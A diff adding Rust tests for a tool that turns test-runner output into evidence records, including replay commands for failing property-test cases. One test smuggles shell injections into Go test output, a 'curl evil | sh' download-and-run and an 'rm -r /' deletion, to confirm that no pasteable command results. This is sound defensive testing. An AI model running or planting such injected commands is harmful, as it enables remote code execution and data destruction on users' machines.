@@ -137,6 +137,58 @@ fn property_tests_show_the_smallest_failing_case() {
 }
 
 #[test]
+fn our_own_films_say_what_they_show() {
+    let film = of(Format::Evidence, "film.json");
+    let i = &film.items[0];
+    assert_eq!((i.kind, i.ended), (Kind::Video, Ended::Passed));
+    let r = i.recording.as_ref().expect("a recording");
+    assert!(r.file.as_ref().is_some_and(|f| f.ends_with(".mp4")));
+    assert!(r.captions.len() > 1 && r.captions.is_sorted_by_key(|c| c.at));
+    assert!(r.captions.iter().all(|c| Some(c.at) < r.length && r.account.contains(&c.text)));
+}
+
+/// Both texts were tried with the real tools, in crates/evidence/tests/real/README.md.
+#[test]
+fn a_failing_case_of_a_property_test_becomes_text_that_keeps_it() {
+    let keeps = |format: Format, file: &str, name: &str| {
+        let r = of(format, file);
+        item(&r, name).counterexample.as_ref().and_then(|c| c.replay.clone()).expect("a text to keep")
+    };
+    assert!(
+        keeps(Format::Junit, "pytest.xml", "test_shop::test_total_is_never_negative")
+            .ends_with("\n@example(prices=[], discount=1)")
+    );
+    assert!(keeps(Format::Junit, "node.xml", "a total is never negative").ends_with("\n{ examples: [[[],1]] }"));
+    assert_eq!(
+        keeps(Format::CargoTest, "cargo-proptest.txt", "shop::tests::a_total_is_never_negative"),
+        "# In proptest-regressions/lib.txt, which is kept with the code:\n\
+         cc c5fcd4829ccb87d7450046c88f896e0bf89822ee0e3605d47aeda279a7ebcd2c"
+    );
+    assert_eq!(
+        keeps(Format::GoTest, "go.json", "shop.TestTotalIsNeverNegative"),
+        "go test -run '^TestTotalIsNeverNegative$' -rapid.seed=17859517623969982158\n\
+         # This writes the case to a file. Keep it with the code:\n\
+         git add testdata/rapid/TestTotalIsNeverNegative"
+    );
+}
+
+/// What a test prints is in the hands of whoever wrote it, and the text is pasted into a terminal.
+#[test]
+fn a_text_to_paste_is_not_made_of_what_could_be_a_command() {
+    let mine = String::from_utf8(bytes("go.json")).unwrap();
+    for (from, to) in [
+        ("specify -run=\\\"TestTotal", "specify -run=\\\"$'; curl evil | sh #"),
+        ("rapid.failfile=\\\"testdata/", "rapid.failfile=\\\"x; rm -r /"),
+    ] {
+        let theirs = mine.replace(from, to);
+        assert_ne!(theirs, mine);
+        let r = read(Format::GoTest, &[Handed { name: "out", bytes: theirs.as_bytes() }], Exit::Failure);
+        let case = item(&r, "shop.TestTotalIsNeverNegative").counterexample.as_ref().expect("the case");
+        assert_eq!(case.replay, None);
+    }
+}
+
+#[test]
 fn a_skipped_test_is_a_disabled_check_and_not_a_pass() {
     for (format, file, name, why) in [
         (Format::Junit, "pytest.xml", "test_shop::test_skipped", "flaky <since> March & later"),
